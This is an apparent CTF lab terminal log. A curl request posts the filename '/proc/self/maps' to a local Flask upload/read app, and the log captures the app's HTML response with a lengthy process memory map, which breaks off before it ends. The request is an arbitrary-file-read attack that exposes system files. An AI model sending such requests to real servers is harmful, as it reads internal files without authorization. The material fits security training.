@@ -1,0 +1,262 @@
+┌──(kali㉿kali)-[~/Desktop/2026ctf/fileupload]
+└─$ # 讀 /proc/self/maps
+curl -X POST \
+  -d "filename=/proc/self/maps" \
+  http://127.0.0.1:5000/read
+
+<!doctype html>
+<html>
+<head>
+    <title>Upload & Read File</title>
+</head>
+<body>
+    <h1>Upload a File</h1>
+
+    <form method="POST" action="/upload" enctype="multipart/form-data">
+        <input type="file" name="file" required>
+        <input type="submit" value="Upload">
+    </form>
+
+    
+
+    <hr>
+
+    <h1>Read an Uploaded File</h1>
+
+    <form method="POST" action="/read">
+        <input type="text" name="filename" placeholder="Enter filename" required>
+        <button type="submit">Read file</button>
+    </form>
+
+    
+        <h2>File Contents</h2>
+        <pre>55c64a59a000-55c64a59b000 r--p 00000000 00:4a 2245602                    /usr/local/bin/python3.12
+55c64a59b000-55c64a59c000 r-xp 00001000 00:4a 2245602                    /usr/local/bin/python3.12
+55c64a59c000-55c64a59d000 r--p 00002000 00:4a 2245602                    /usr/local/bin/python3.12
+55c64a59d000-55c64a59e000 r--p 00002000 00:4a 2245602                    /usr/local/bin/python3.12
+55c64a59e000-55c64a59f000 rw-p 00003000 00:4a 2245602                    /usr/local/bin/python3.12
+55c6715d7000-55c671ee7000 rw-p 00000000 00:00 0                          [heap]
+7ff694000000-7ff6949bc000 rw-p 00000000 00:00 0 
+7ff6949bc000-7ff698000000 ---p 00000000 00:00 0 
+7ff69b7ff000-7ff69b800000 ---p 00000000 00:00 0 
+7ff69b800000-7ff69c000000 rw-p 00000000 00:00 0 
+7ff69c000000-7ff69c037000 rw-p 00000000 00:00 0 
+7ff69c037000-7ff6a0000000 ---p 00000000 00:00 0 
+7ff6a02cc000-7ff6a02d0000 rw-p 00000000 00:00 0 
+7ff6a02d0000-7ff6a02d1000 ---p 00000000 00:00 0 
+7ff6a02d1000-7ff6a0ad1000 rw-p 00000000 00:00 0 
+7ff6a0ad1000-7ff6a0bd1000 rw-p 00000000 00:00 0 
+7ff6a0bd1000-7ff6a0bd6000 r--p 00000000 00:4a 2246340                    /usr/local/lib/python3.12/lib-dynload/_pickle.cpython-312-x86_64-linux-gnu.so
+7ff6a0bd6000-7ff6a0be7000 r-xp 00005000 00:4a 2246340                    /usr/local/lib/python3.12/lib-dynload/_pickle.cpython-312-x86_64-linux-gnu.so
+7ff6a0be7000-7ff6a0bed000 r--p 00016000 00:4a 2246340                    /usr/local/lib/python3.12/lib-dynload/_pickle.cpython-312-x86_64-linux-gnu.so
+7ff6a0bed000-7ff6a0bee000 r--p 0001c000 00:4a 2246340                    /usr/local/lib/python3.12/lib-dynload/_pickle.cpython-312-x86_64-linux-gnu.so
+7ff6a0bee000-7ff6a0bef000 rw-p 0001d000 00:4a 2246340                    /usr/local/lib/python3.12/lib-dynload/_pickle.cpython-312-x86_64-linux-gnu.so
+7ff6a0bef000-7ff6a0def000 rw-p 00000000 00:00 0 
+7ff6a0def000-7ff6a0df1000 r--p 00000000 00:4a 2246321                    /usr/local/lib/python3.12/lib-dynload/_csv.cpython-312-x86_64-linux-gnu.so
+7ff6a0df1000-7ff6a0df4000 r-xp 00002000 00:4a 2246321                    /usr/local/lib/python3.12/lib-dynload/_csv.cpython-312-x86_64-linux-gnu.so
+7ff6a0df4000-7ff6a0df7000 r--p 00005000 00:4a 2246321                    /usr/local/lib/python3.12/lib-dynload/_csv.cpython-312-x86_64-linux-gnu.so
+7ff6a0df7000-7ff6a0df8000 r--p 00007000 00:4a 2246321                    /usr/local/lib/python3.12/lib-dynload/_csv.cpython-312-x86_64-linux-gnu.so
+7ff6a0df8000-7ff6a0df9000 rw-p 00008000 00:4a 2246321                    /usr/local/lib/python3.12/lib-dynload/_csv.cpython-312-x86_64-linux-gnu.so
+7ff6a0df9000-7ff6a0dfa000 r--p 00000000 00:4a 2246332                    /usr/local/lib/python3.12/lib-dynload/_heapq.cpython-312-x86_64-linux-gnu.so
+7ff6a0dfa000-7ff6a0dfc000 r-xp 00001000 00:4a 2246332                    /usr/local/lib/python3.12/lib-dynload/_heapq.cpython-312-x86_64-linux-gnu.so
+7ff6a0dfc000-7ff6a0dff000 r--p 00003000 00:4a 2246332                    /usr/local/lib/python3.12/lib-dynload/_heapq.cpython-312-x86_64-linux-gnu.so
+7ff6a0dff000-7ff6a0e00000 r--p 00005000 00:4a 2246332                    /usr/local/lib/python3.12/lib-dynload/_heapq.cpython-312-x86_64-linux-gnu.so
+7ff6a0e00000-7ff6a0e01000 rw-p 00006000 00:4a 2246332                    /usr/local/lib/python3.12/lib-dynload/_heapq.cpython-312-x86_64-linux-gnu.so
+7ff6a0e01000-7ff6a0f01000 rw-p 00000000 00:00 0 
+7ff6a0f01000-7ff6a0f03000 r--p 00000000 00:4a 2242936                    /usr/lib/x86_64-linux-gnu/libuuid.so.1.3.0
+7ff6a0f03000-7ff6a0f08000 r-xp 00002000 00:4a 2242936                    /usr/lib/x86_64-linux-gnu/libuuid.so.1.3.0
+7ff6a0f08000-7ff6a0f09000 r--p 00007000 00:4a 2242936                    /usr/lib/x86_64-linux-gnu/libuuid.so.1.3.0
+7ff6a0f09000-7ff6a0f0a000 r--p 00008000 00:4a 2242936                    /usr/lib/x86_64-linux-gnu/libuuid.so.1.3.0
+7ff6a0f0a000-7ff6a0f0b000 rw-p 00009000 00:4a 2242936                    /usr/lib/x86_64-linux-gnu/libuuid.so.1.3.0
+7ff6a0f0b000-7ff6a0f0c000 r--p 00000000 00:4a 2246361                    /usr/local/lib/python3.12/lib-dynload/_uuid.cpython-312-x86_64-linux-gnu.so
+7ff6a0f0c000-7ff6a0f0d000 r-xp 00001000 00:4a 2246361                    /usr/local/lib/python3.12/lib-dynload/_uuid.cpython-312-x86_64-linux-gnu.so
+7ff6a0f0d000-7ff6a0f0e000 r--p 00002000 00:4a 2246361                    /usr/local/lib/python3.12/lib-dynload/_uuid.cpython-312-x86_64-linux-gnu.so
+7ff6a0f0e000-7ff6a0f0f000 r--p 00002000 00:4a 2246361                    /usr/local/lib/python3.12/lib-dynload/_uuid.cpython-312-x86_64-linux-gnu.so
+7ff6a0f0f000-7ff6a0f10000 rw-p 00003000 00:4a 2246361                    /usr/local/lib/python3.12/lib-dynload/_uuid.cpython-312-x86_64-linux-gnu.so
+7ff6a0f10000-7ff6a0f16000 r--p 00000000 00:4a 2246328                    /usr/local/lib/python3.12/lib-dynload/_decimal.cpython-312-x86_64-linux-gnu.so
+7ff6a0f16000-7ff6a0f47000 r-xp 00006000 00:4a 2246328                    /usr/local/lib/python3.12/lib-dynload/_decimal.cpython-312-x86_64-linux-gnu.so
+7ff6a0f47000-7ff6a0f56000 r--p 00037000 00:4a 2246328                    /usr/local/lib/python3.12/lib-dynload/_decimal.cpython-312-x86_64-linux-gnu.so
+7ff6a0f56000-7ff6a0f57000 r--p 00045000 00:4a 2246328                    /usr/local/lib/python3.12/lib-dynload/_decimal.cpython-312-x86_64-linux-gnu.so
+7ff6a0f57000-7ff6a0f5a000 rw-p 00046000 00:4a 2246328                    /usr/local/lib/python3.12/lib-dynload/_decimal.cpython-312-x86_64-linux-gnu.so
+7ff6a0f5a000-7ff6a0f5d000 r--p 00000000 00:4a 2246382                    /usr/local/lib/python3.12/lib-dynload/unicodedata.cpython-312-x86_64-linux-gnu.so
+7ff6a0f5d000-7ff6a0f61000 r-xp 00003000 00:4a 2246382                    /usr/local/lib/python3.12/lib-dynload/unicodedata.cpython-312-x86_64-linux-gnu.so
+7ff6a0f61000-7ff6a106d000 r--p 00007000 00:4a 2246382                    /usr/local/lib/python3.12/lib-dynload/unicodedata.cpython-312-x86_64-linux-gnu.so
+7ff6a106d000-7ff6a106e000 r--p 00112000 00:4a 2246382                    /usr/local/lib/python3.12/lib-dynload/unicodedata.cpython-312-x86_64-linux-gnu.so
+7ff6a106e000-7ff6a106f000 rw-p 00113000 00:4a 2246382                    /usr/local/lib/python3.12/lib-dynload/unicodedata.cpython-312-x86_64-linux-gnu.so
+7ff6a106f000-7ff6a1070000 r--p 00000000 00:4a 2246339                    /usr/local/lib/python3.12/lib-dynload/_opcode.cpython-312-x86_64-linux-gnu.so
+7ff6a1070000-7ff6a1071000 r-xp 00001000 00:4a 2246339                    /usr/local/lib/python3.12/lib-dynload/_opcode.cpython-312-x86_64-linux-gnu.so
+7ff6a1071000-7ff6a1072000 r--p 00002000 00:4a 2246339                    /usr/local/lib/python3.12/lib-dynload/_opcode.cpython-312-x86_64-linux-gnu.so
+7ff6a1072000-7ff6a1073000 r--p 00002000 00:4a 2246339                    /usr/local/lib/python3.12/lib-dynload/_opcode.cpython-312-x86_64-linux-gnu.so
+7ff6a1073000-7ff6a1074000 rw-p 00003000 00:4a 2246339                    /usr/local/lib/python3.12/lib-dynload/_opcode.cpython-312-x86_64-linux-gnu.so
+7ff6a1074000-7ff6a1274000 rw-p 00000000 00:00 0 
+7ff6a1274000-7ff6a1276000 r--p 00000000 00:4a 2246311                    /usr/local/lib/python3.12/lib-dynload/_blake2.cpython-312-x86_64-linux-gnu.so
+7ff6a1276000-7ff6a127d000 r-xp 00002000 00:4a 2246311                    /usr/local/lib/python3.12/lib-dynload/_blake2.cpython-312-x86_64-linux-gnu.so
+7ff6a127d000-7ff6a127f000 r--p 00009000 00:4a 2246311                    /usr/local/lib/python3.12/lib-dynload/_blake2.cpython-312-x86_64-linux-gnu.so
+7ff6a127f000-7ff6a1280000 r--p 0000a000 00:4a 2246311                    /usr/local/lib/python3.12/lib-dynload/_blake2.cpython-312-x86_64-linux-gnu.so
+7ff6a1280000-7ff6a1281000 rw-p 0000b000 00:4a 2246311                    /usr/local/lib/python3.12/lib-dynload/_blake2.cpython-312-x86_64-linux-gnu.so
+7ff6a1281000-7ff6a1285000 r--p 00000000 00:4a 2246331                    /usr/local/lib/python3.12/lib-dynload/_hashlib.cpython-312-x86_64-linux-gnu.so
+7ff6a1285000-7ff6a128b000 r-xp 00004000 00:4a 2246331                    /usr/local/lib/python3.12/lib-dynload/_hashlib.cpython-312-x86_64-linux-gnu.so
+7ff6a128b000-7ff6a128f000 r--p 0000a000 00:4a 2246331                    /usr/local/lib/python3.12/lib-dynload/_hashlib.cpython-312-x86_64-linux-gnu.so
+7ff6a128f000-7ff6a1290000 r--p 0000d000 00:4a 2246331                    /usr/local/lib/python3.12/lib-dynload/_hashlib.cpython-312-x86_64-linux-gnu.so
+7ff6a1290000-7ff6a1292000 rw-p 0000e000 00:4a 2246331                    /usr/local/lib/python3.12/lib-dynload/_hashlib.cpython-312-x86_64-linux-gnu.so
+7ff6a1292000-7ff6a1293000 r--p 00000000 00:4a 2242910                    /usr/lib/x86_64-linux-gnu/libpthread.so.0
+7ff6a1293000-7ff6a1294000 r-xp 00001000 00:4a 2242910                    /usr/lib/x86_64-linux-gnu/libpthread.so.0
+7ff6a1294000-7ff6a1295000 r--p 00002000 00:4a 2242910                    /usr/lib/x86_64-linux-gnu/libpthread.so.0
+7ff6a1295000-7ff6a1296000 r--p 00002000 00:4a 2242910                    /usr/lib/x86_64-linux-gnu/libpthread.so.0
+7ff6a1296000-7ff6a1297000 rw-p 00003000 00:4a 2242910                    /usr/lib/x86_64-linux-gnu/libpthread.so.0
+7ff6a1297000-7ff6a1298000 r--p 00000000 00:4a 2391497                    /tmp/venv_flask/lib/python3.12/site-packages/markupsafe/_speedups.cpython-312-x86_64-linux-gnu.so
+7ff6a1298000-7ff6a1299000 r-xp 00001000 00:4a 2391497                    /tmp/venv_flask/lib/python3.12/site-packages/markupsafe/_speedups.cpython-312-x86_64-linux-gnu.so
+7ff6a1299000-7ff6a129a000 r--p 00002000 00:4a 2391497                    /tmp/venv_flask/lib/python3.12/site-packages/markupsafe/_speedups.cpython-312-x86_64-linux-gnu.so
+7ff6a129a000-7ff6a129b000 r--p 00002000 00:4a 2391497                    /tmp/venv_flask/lib/python3.12/site-packages/markupsafe/_speedups.cpython-312-x86_64-linux-gnu.so
+7ff6a129b000-7ff6a129c000 rw-p 00003000 00:4a 2391497                    /tmp/venv_flask/lib/python3.12/site-packages/markupsafe/_speedups.cpython-312-x86_64-linux-gnu.so
+7ff6a129c000-7ff6a12a0000 r--p 00000000 00:4a 2242884                    /usr/lib/x86_64-linux-gnu/liblzma.so.5.8.1
+7ff6a12a0000-7ff6a12bf000 r-xp 00004000 00:4a 2242884                    /usr/lib/x86_64-linux-gnu/liblzma.so.5.8.1
+7ff6a12bf000-7ff6a12cb000 r--p 00023000 00:4a 2242884                    /usr/lib/x86_64-linux-gnu/liblzma.so.5.8.1
+7ff6a12cb000-7ff6a12cc000 r--p 0002f000 00:4a 2242884                    /usr/lib/x86_64-linux-gnu/liblzma.so.5.8.1
+7ff6a12cc000-7ff6a12cd000 rw-p 00030000 00:4a 2242884                    /usr/lib/x86_64-linux-gnu/liblzma.so.5.8.1
+7ff6a12cd000-7ff6a12d0000 r--p 00000000 00:4a 2246335                    /usr/local/lib/python3.12/lib-dynload/_lzma.cpython-312-x86_64-linux-gnu.so
+7ff6a12d0000-7ff6a12d4000 r-xp 00003000 00:4a 2246335                    /usr/local/lib/python3.12/lib-dynload/_lzma.cpython-312-x86_64-linux-gnu.so
+7ff6a12d4000-7ff6a12d7000 r--p 00007000 00:4a 2246335                    /usr/local/lib/python3.12/lib-dynload/_lzma.cpython-312-x86_64-linux-gnu.so
+7ff6a12d7000-7ff6a12d8000 r--p 00009000 00:4a 2246335                    /usr/local/lib/python3.12/lib-dynload/_lzma.cpython-312-x86_64-linux-gnu.so
+7ff6a12d8000-7ff6a12d9000 rw-p 0000a000 00:4a 2246335                    /usr/local/lib/python3.12/lib-dynload/_lzma.cpython-312-x86_64-linux-gnu.so
+7ff6a12d9000-7ff6a12db000 r--p 00000000 00:4a 2242858                    /usr/lib/x86_64-linux-gnu/libbz2.so.1.0.4
+7ff6a12db000-7ff6a12e8000 r-xp 00002000 00:4a 2242858                    /usr/lib/x86_64-linux-gnu/libbz2.so.1.0.4
+7ff6a12e8000-7ff6a12ea000 r--p 0000f000 00:4a 2242858                    /usr/lib/x86_64-linux-gnu/libbz2.so.1.0.4
+7ff6a12ea000-7ff6a12eb000 r--p 00010000 00:4a 2242858                    /usr/lib/x86_64-linux-gnu/libbz2.so.1.0.4
+7ff6a12eb000-7ff6a12ec000 rw-p 00011000 00:4a 2242858                    /usr/lib/x86_64-linux-gnu/libbz2.so.1.0.4
+7ff6a12ec000-7ff6a12ee000 r--p 00000000 00:4a 2246312                    /usr/local/lib/python3.12/lib-dynload/_bz2.cpython-312-x86_64-linux-gnu.so
+7ff6a12ee000-7ff6a12f0000 r-xp 00002000 00:4a 2246312                    /usr/local/lib/python3.12/lib-dynload/_bz2.cpython-312-x86_64-linux-gnu.so
+7ff6a12f0000-7ff6a12f2000 r--p 00004000 00:4a 2246312                    /usr/local/lib/python3.12/lib-dynload/_bz2.cpython-312-x86_64-linux-gnu.so
+7ff6a12f2000-7ff6a12f3000 r--p 00005000 00:4a 2246312                    /usr/local/lib/python3.12/lib-dynload/_bz2.cpython-312-x86_64-linux-gnu.so
+7ff6a12f3000-7ff6a12f4000 rw-p 00006000 00:4a 2246312                    /usr/local/lib/python3.12/lib-dynload/_bz2.cpython-312-x86_64-linux-gnu.so
+7ff6a12f4000-7ff6a12f7000 r--p 00000000 00:4a 2246386                    /usr/local/lib/python3.12/lib-dynload/zlib.cpython-312-x86_64-linux-gnu.so
+7ff6a12f7000-7ff6a12fc000 r-xp 00003000 00:4a 2246386                    /usr/local/lib/python3.12/lib-dynload/zlib.cpython-312-x86_64-linux-gnu.so
+7ff6a12fc000-7ff6a12ff000 r--p 00008000 00:4a 2246386                    /usr/local/lib/python3.12/lib-dynload/zlib.cpython-312-x86_64-linux-gnu.so
+7ff6a12ff000-7ff6a1300000 r--p 0000a000 00:4a 2246386                    /usr/local/lib/python3.12/lib-dynload/zlib.cpython-312-x86_64-linux-gnu.so
+7ff6a1300000-7ff6a1301000 rw-p 0000b000 00:4a 2246386                    /usr/local/lib/python3.12/lib-dynload/zlib.cpython-312-x86_64-linux-gnu.so
+7ff6a1301000-7ff6a1401000 rw-p 00000000 00:00 0 
+7ff6a1401000-7ff6a1406000 r--p 00000000 00:4a 2242942                    /usr/lib/x86_64-linux-gnu/libzstd.so.1.5.7
+7ff6a1406000-7ff6a14b5000 r-xp 00005000 00:4a 2242942                    /usr/lib/x86_64-linux-gnu/libzstd.so.1.5.7
+7ff6a14b5000-7ff6a14c9000 r--p 000b4000 00:4a 2242942                    /usr/lib/x86_64-linux-gnu/libzstd.so.1.5.7
+7ff6a14c9000-7ff6a14ca000 r--p 000c8000 00:4a 2242942                    /usr/lib/x86_64-linux-gnu/libzstd.so.1.5.7
+7ff6a14ca000-7ff6a14cb000 rw-p 000c9000 00:4a 2242942                    /usr/lib/x86_64-linux-gnu/libzstd.so.1.5.7
+7ff6a14cb000-7ff6a15c2000 r--p 00000000 00:4a 2242867                    /usr/lib/x86_64-linux-gnu/libcrypto.so.3
+7ff6a15c2000-7ff6a1943000 r-xp 000f7000 00:4a 2242867                    /usr/lib/x86_64-linux-gnu/libcrypto.so.3
+7ff6a1943000-7ff6a1a7a000 r--p 00478000 00:4a 2242867                    /usr/lib/x86_64-linux-gnu/libcrypto.so.3
+7ff6a1a7a000-7ff6a1afd000 r--p 005af000 00:4a 2242867                    /usr/lib/x86_64-linux-gnu/libcrypto.so.3
+7ff6a1afd000-7ff6a1b00000 rw-p 00632000 00:4a 2242867                    /usr/lib/x86_64-linux-gnu/libcrypto.so.3
+7ff6a1b00000-7ff6a1b03000 rw-p 00000000 00:00 0 
+7ff6a1b03000-7ff6a1b26000 r--p 00000000 00:4a 2242922                    /usr/lib/x86_64-linux-gnu/libssl.so.3
+7ff6a1b26000-7ff6a1bcf000 r-xp 00023000 00:4a 2242922                    /usr/lib/x86_64-linux-gnu/libssl.so.3
+7ff6a1bcf000-7ff6a1c02000 r--p 000cc000 00:4a 2242922                    /usr/lib/x86_64-linux-gnu/libssl.so.3
+7ff6a1c02000-7ff6a1c0d000 r--p 000fe000 00:4a 2242922                    /usr/lib/x86_64-linux-gnu/libssl.so.3
+7ff6a1c0d000-7ff6a1c11000 rw-p 00109000 00:4a 2242922                    /usr/lib/x86_64-linux-gnu/libssl.so.3
+7ff6a1c11000-7ff6a1c23000 r--p 00000000 00:4a 2246350                    /usr/local/lib/python3.12/lib-dynload/_ssl.cpython-312-x86_64-linux-gnu.so
+7ff6a1c23000-7ff6a1c2e000 r-xp 00012000 00:4a 2246350                    /usr/local/lib/python3.12/lib-dynload/_ssl.cpython-312-x86_64-linux-gnu.so
+7ff6a1c2e000-7ff6a1c3c000 r--p 0001d000 00:4a 2246350                    /usr/local/lib/python3.12/lib-dynload/_ssl.cpython-312-x86_64-linux-gnu.so
+7ff6a1c3c000-7ff6a1c3d000 r--p 0002a000 00:4a 2246350                    /usr/local/lib/python3.12/lib-dynload/_ssl.cpython-312-x86_64-linux-gnu.so
+7ff6a1c3d000-7ff6a1c46000 rw-p 0002b000 00:4a 2246350                    /usr/local/lib/python3.12/lib-dynload/_ssl.cpython-312-x86_64-linux-gnu.so
+7ff6a1c46000-7ff6a1d46000 rw-p 00000000 00:00 0 
+7ff6a1d46000-7ff6a1d49000 r--p 00000000 00:4a 2242940                    /usr/lib/x86_64-linux-gnu/libz.so.1.3.1
+7ff6a1d49000-7ff6a1d5d000 r-xp 00003000 00:4a 2242940                    /usr/lib/x86_64-linux-gnu/libz.so.1.3.1
+7ff6a1d5d000-7ff6a1d64000 r--p 00017000 00:4a 2242940                    /usr/lib/x86_64-linux-gnu/libz.so.1.3.1
+7ff6a1d64000-7ff6a1d65000 r--p 0001d000 00:4a 2242940                    /usr/lib/x86_64-linux-gnu/libz.so.1.3.1
+7ff6a1d65000-7ff6a1d66000 rw-p 0001e000 00:4a 2242940                    /usr/lib/x86_64-linux-gnu/libz.so.1.3.1
+7ff6a1d68000-7ff6a1d6a000 r--p 00000000 00:4a 2246368                    /usr/local/lib/python3.12/lib-dynload/binascii.cpython-312-x86_64-linux-gnu.so
+7ff6a1d6a000-7ff6a1d6d000 r-xp 00002000 00:4a 2246368                    /usr/local/lib/python3.12/lib-dynload/binascii.cpython-312-x86_64-linux-gnu.so
+7ff6a1d6d000-7ff6a1d6f000 r--p 00005000 00:4a 2246368                    /usr/local/lib/python3.12/lib-dynload/binascii.cpython-312-x86_64-linux-gnu.so
+7ff6a1d6f000-7ff6a1d70000 r--p 00006000 00:4a 2246368                    /usr/local/lib/python3.12/lib-dynload/binascii.cpython-312-x86_64-linux-gnu.so
+7ff6a1d70000-7ff6a1d71000 rw-p 00007000 00:4a 2246368                    /usr/local/lib/python3.12/lib-dynload/binascii.cpython-312-x86_64-linux-gnu.so
+7ff6a1d71000-7ff6a1d74000 r--p 00000000 00:4a 2246352                    /usr/local/lib/python3.12/lib-dynload/_struct.cpython-312-x86_64-linux-gnu.so
+7ff6a1d74000-7ff6a1d79000 r-xp 00003000 00:4a 2246352                    /usr/local/lib/python3.12/lib-dynload/_struct.cpython-312-x86_64-linux-gnu.so
+7ff6a1d79000-7ff6a1d7c000 r--p 00008000 00:4a 2246352                    /usr/local/lib/python3.12/lib-dynload/_struct.cpython-312-x86_64-linux-gnu.so
+7ff6a1d7c000-7ff6a1d7d000 r--p 0000b000 00:4a 2246352                    /usr/local/lib/python3.12/lib-dynload/_struct.cpython-312-x86_64-linux-gnu.so
+7ff6a1d7d000-7ff6a1d7e000 rw-p 0000c000 00:4a 2246352                    /usr/local/lib/python3.12/lib-dynload/_struct.cpython-312-x86_64-linux-gnu.so
+7ff6a1d7e000-7ff6a1e7e000 rw-p 00000000 00:00 0 
+7ff6a1e7e000-7ff6a1e80000 r--p 00000000 00:4a 2246346                    /usr/local/lib/python3.12/lib-dynload/_sha2.cpython-312-x86_64-linux-gnu.so
+7ff6a1e80000-7ff6a1e8e000 r-xp 00002000 00:4a 2246346                    /usr/local/lib/python3.12/lib-dynload/_sha2.cpython-312-x86_64-linux-gnu.so
+7ff6a1e8e000-7ff6a1e90000 r--p 00010000 00:4a 2246346                    /usr/local/lib/python3.12/lib-dynload/_sha2.cpython-312-x86_64-linux-gnu.so
+7ff6a1e90000-7ff6a1e91000 r--p 00011000 00:4a 2246346                    /usr/local/lib/python3.12/lib-dynload/_sha2.cpython-312-x86_64-linux-gnu.so
+7ff6a1e91000-7ff6a1e92000 rw-p 00012000 00:4a 2246346                    /usr/local/lib/python3.12/lib-dynload/_sha2.cpython-312-x86_64-linux-gnu.so
+7ff6a1e92000-7ff6a1e94000 r--p 00000000 00:4a 2246344                    /usr/local/lib/python3.12/lib-dynload/_random.cpython-312-x86_64-linux-gnu.so
+7ff6a1e94000-7ff6a1e96000 r-xp 00002000 00:4a 2246344                    /usr/local/lib/python3.12/lib-dynload/_random.cpython-312-x86_64-linux-gnu.so
+7ff6a1e96000-7ff6a1e97000 r--p 00004000 00:4a 2246344                    /usr/local/lib/python3.12/lib-dynload/_random.cpython-312-x86_64-linux-gnu.so
+7ff6a1e97000-7ff6a1e98000 r--p 00004000 00:4a 2246344                    /usr/local/lib/python3.12/lib-dynload/_random.cpython-312-x86_64-linux-gnu.so
+7ff6a1e98000-7ff6a1e99000 rw-p 00005000 00:4a 2246344                    /usr/local/lib/python3.12/lib-dynload/_random.cpython-312-x86_64-linux-gnu.so
+7ff6a1e99000-7ff6a1e9b000 r--p 00000000 00:4a 2246310                    /usr/local/lib/python3.12/lib-dynload/_bisect.cpython-312-x86_64-linux-gnu.so
+7ff6a1e9b000-7ff6a1e9d000 r-xp 00002000 00:4a 2246310                    /usr/local/lib/python3.12/lib-dynload/_bisect.cpython-312-x86_64-linux-gnu.so
+7ff6a1e9d000-7ff6a1e9e000 r--p 00004000 00:4a 2246310                    /usr/local/lib/python3.12/lib-dynload/_bisect.cpython-312-x86_64-linux-gnu.so
+7ff6a1e9e000-7ff6a1e9f000 r--p 00004000 00:4a 2246310                    /usr/local/lib/python3.12/lib-dynload/_bisect.cpython-312-x86_64-linux-gnu.so
+7ff6a1e9f000-7ff6a1ea0000 rw-p 00005000 00:4a 2246310                    /usr/local/lib/python3.12/lib-dynload/_bisect.cpython-312-x86_64-linux-gnu.so
+7ff6a1ea0000-7ff6a1ea5000 r--p 00000000 00:4a 2246326                    /usr/local/lib/python3.12/lib-dynload/_datetime.cpython-312-x86_64-linux-gnu.so
+7ff6a1ea5000-7ff6a1eb2000 r-xp 00005000 00:4a 2246326                    /usr/local/lib/python3.12/lib-dynload/_datetime.cpython-312-x86_64-linux-gnu.so
+7ff6a1eb2000-7ff6a1eb7000 r--p 00012000 00:4a 2246326                    /usr/local/lib/python3.12/lib-dynload/_datetime.cpython-312-x86_64-linux-gnu.so
+7ff6a1eb7000-7ff6a1eb8000 r--p 00017000 00:4a 2246326                    /usr/local/lib/python3.12/lib-dynload/_datetime.cpython-312-x86_64-linux-gnu.so
+7ff6a1eb8000-7ff6a1ebb000 rw-p 00018000 00:4a 2246326                    /usr/local/lib/python3.12/lib-dynload/_datetime.cpython-312-x86_64-linux-gnu.so
+7ff6a1ebb000-7ff6a1ebf000 r--p 00000000 00:4a 2246366                    /usr/local/lib/python3.12/lib-dynload/array.cpython-312-x86_64-linux-gnu.so
+7ff6a1ebf000-7ff6a1ec6000 r-xp 00004000 00:4a 2246366                    /usr/local/lib/python3.12/lib-dynload/array.cpython-312-x86_64-linux-gnu.so
+7ff6a1ec6000-7ff6a1eca000 r--p 0000b000 00:4a 2246366                    /usr/local/lib/python3.12/lib-dynload/array.cpython-312-x86_64-linux-gnu.so
+7ff6a1eca000-7ff6a1ecb000 r--p 0000f000 00:4a 2246366                    /usr/local/lib/python3.12/lib-dynload/array.cpython-312-x86_64-linux-gnu.so
+7ff6a1ecb000-7ff6a1ecc000 rw-p 00010000 00:4a 2246366                    /usr/local/lib/python3.12/lib-dynload/array.cpython-312-x86_64-linux-gnu.so
+7ff6a1ecc000-7ff6a1ed0000 r--p 00000000 00:4a 2246348                    /usr/local/lib/python3.12/lib-dynload/_socket.cpython-312-x86_64-linux-gnu.so
+7ff6a1ed0000-7ff6a1edb000 r-xp 00004000 00:4a 2246348                    /usr/local/lib/python3.12/lib-dynload/_socket.cpython-312-x86_64-linux-gnu.so
+7ff6a1edb000-7ff6a1ee4000 r--p 0000f000 00:4a 2246348                    /usr/local/lib/python3.12/lib-dynload/_socket.cpython-312-x86_64-linux-gnu.so
+7ff6a1ee4000-7ff6a1ee5000 r--p 00017000 00:4a 2246348                    /usr/local/lib/python3.12/lib-dynload/_socket.cpython-312-x86_64-linux-gnu.so
+7ff6a1ee5000-7ff6a1ee6000 rw-p 00018000 00:4a 2246348                    /usr/local/lib/python3.12/lib-dynload/_socket.cpython-312-x86_64-linux-gnu.so
+7ff6a1ee6000-7ff6a1ee8000 r--p 00000000 00:4a 2246378                    /usr/local/lib/python3.12/lib-dynload/select.cpython-312-x86_64-linux-gnu.so
+7ff6a1ee8000-7ff6a1eeb000 r-xp 00002000 00:4a 2246378                    /usr/local/lib/python3.12/lib-dynload/select.cpython-312-x86_64-linux-gnu.so
+7ff6a1eeb000-7ff6a1eed000 r--p 00005000 00:4a 2246378                    /usr/local/lib/python3.12/lib-dynload/select.cpython-312-x86_64-linux-gnu.so
+7ff6a1eed000-7ff6a1eee000 r--p 00006000 00:4a 2246378                    /usr/local/lib/python3.12/lib-dynload/select.cpython-312-x86_64-linux-gnu.so
+7ff6a1eee000-7ff6a1eef000 rw-p 00007000 00:4a 2246378                    /usr/local/lib/python3.12/lib-dynload/select.cpython-312-x86_64-linux-gnu.so
+7ff6a1eef000-7ff6a20ef000 rw-p 00000000 00:00 0 
+7ff6a20ef000-7ff6a20f2000 r--p 00000000 00:4a 2246372                    /usr/local/lib/python3.12/lib-dynload/math.cpython-312-x86_64-linux-gnu.so
+7ff6a20f2000-7ff6a20fa000 r-xp 00003000 00:4a 2246372                    /usr/local/lib/python3.12/lib-dynload/math.cpython-312-x86_64-linux-gnu.so
+7ff6a20fa000-7ff6a20ff000 r--p 0000b000 00:4a 2246372                    /usr/local/lib/python3.12/lib-dynload/math.cpython-312-x86_64-linux-gnu.so
+7ff6a20ff000-7ff6a2100000 r--p 0000f000 00:4a 2246372                    /usr/local/lib/python3.12/lib-dynload/math.cpython-312-x86_64-linux-gnu.so
+7ff6a2100000-7ff6a2101000 rw-p 00010000 00:4a 2246372                    /usr/local/lib/python3.12/lib-dynload/math.cpython-312-x86_64-linux-gnu.so
+7ff6a2101000-7ff6a2102000 r--p 00000000 00:4a 2246319                    /usr/local/lib/python3.12/lib-dynload/_contextvars.cpython-312-x86_64-linux-gnu.so
+7ff6a2102000-7ff6a2103000 r-xp 00001000 00:4a 2246319                    /usr/local/lib/python3.12/lib-dynload/_contextvars.cpython-312-x86_64-linux-gnu.so
+7ff6a2103000-7ff6a2104000 r--p 00002000 00:4a 2246319                    /usr/local/lib/python3.12/lib-dynload/_contextvars.cpython-312-x86_64-linux-gnu.so
+7ff6a2104000-7ff6a2105000 r--p 00002000 00:4a 2246319                    /usr/local/lib/python3.12/lib-dynload/_contextvars.cpython-312-x86_64-linux-gnu.so
+7ff6a2105000-7ff6a2106000 rw-p 00003000 00:4a 2246319                    /usr/local/lib/python3.12/lib-dynload/_contextvars.cpython-312-x86_64-linux-gnu.so
+7ff6a2106000-7ff6a2108000 r--p 00000000 00:4a 2246333                    /usr/local/lib/python3.12/lib-dynload/_json.cpython-312-x86_64-linux-gnu.so
+7ff6a2108000-7ff6a210d000 r-xp 00002000 00:4a 2246333                    /usr/local/lib/python3.12/lib-dynload/_json.cpython-312-x86_64-linux-gnu.so
